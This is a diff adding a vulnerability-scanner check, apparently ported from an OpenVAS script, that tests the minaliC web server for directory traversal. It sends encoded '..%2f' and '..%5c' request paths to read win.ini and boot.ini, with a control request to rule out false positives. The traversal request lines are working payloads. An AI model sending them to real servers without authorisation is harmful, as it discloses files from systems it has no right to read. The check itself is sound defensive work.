@@ -1,0 +1,103 @@
+# minaliC web server <= 1.0 — directory traversal through encoded "..%2f" / "..%5c" request paths
+#
+# The minaliC web server (a small Windows HTTP server, default port 8000) decodes %2f and %5c in the request path
+# after checking it, so a path made of seven "..%2f" or "..%5c" sequences followed by a file name climbs out of the
+# web root and returns any file of the disk the server can read.
+#
+# Detection (QoD 75, read-only): on a server whose reply carries "Server: minaliC", send the request line verbatim
+# (an HTTP client library would normalise the path) with the seven-sequence prefix in both encodings, once as the
+# source writes it (no leading slash) and once with a leading slash, for windows/win.ini and boot.ini. The reply must
+# hold the content of one of them ("for 16-bit app support" or "[boot loader]"). The same request for a random missing
+# file must not show any of them, so a server that returns the same page whatever the path is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_minalic_44393.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file rules out catch-all servers.
+uid: e7b8d597-3fc5-42a4-a15c-a3a27c4e2b6c
+name: "minaliC web server encoded path directory traversal"
+description: |
+  The minaliC web server (1.0 and earlier) decodes encoded slashes and backslashes in the request path after it has
+  checked it, which lets a request climb out of the web root and read any file the server can access.
+
+  This check looks for the minaliC Server header, then requests seven "..%2f" or "..%5c" sequences followed by
+  windows/win.ini or boot.ini, and reports the issue when the reply holds the content of one of them, while the
+  same request for a random non-existent file does not. Nothing is written to the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [minalic, directory-traversal, windows]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2010/gb_minalic_44393.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: trav
+      over: ["..%2f..%2f..%2f..%2f..%2f..%2f..%2f", "/..%2f..%2f..%2f..%2f..%2f..%2f..%2f", "..%5c..%5c..%5c..%5c..%5c..%5c..%5c", "/..%5c..%5c..%5c..%5c..%5c..%5c..%5c"]
+
+  - id: init-boot
+    action: set_var
+    var_name: boot
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{trav}}windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: win
+
+  - id: read-boot
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{trav}}boot.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: boot
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{trav}}windows/{{sc.ctl}}.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("for 16-bit app support", b) || ereg("\\[boot loader\\]", b);
+      let srv = ereg("(?i)Server\\s*:\\s*minaliC", txt.call(win)) || ereg("(?i)Server\\s*:\\s*minaliC", txt.call(boot)) || ereg("(?i)Server\\s*:\\s*minaliC", txt.call(ctl));
+      let any = hit.call(txt.call(win)) || hit.call(txt.call(boot));
+      #{ ok: srv && any && ctl.connected && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "minaliC web server encoded path directory traversal"
+        description: "A request made of encoded ..%2f or ..%5c sequences followed by a Windows system file name returned the content of that file from a minaliC server, while the same request for a random non-existent file did not: any file readable by the server can be disclosed."
+        remediation: "Replace the minaliC web server with a maintained one, or stop exposing it to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{trav}}windows/win.ini (or boot.ini) on a minaliC server returned system file content; a random non-existent file did not"
+      stop: true
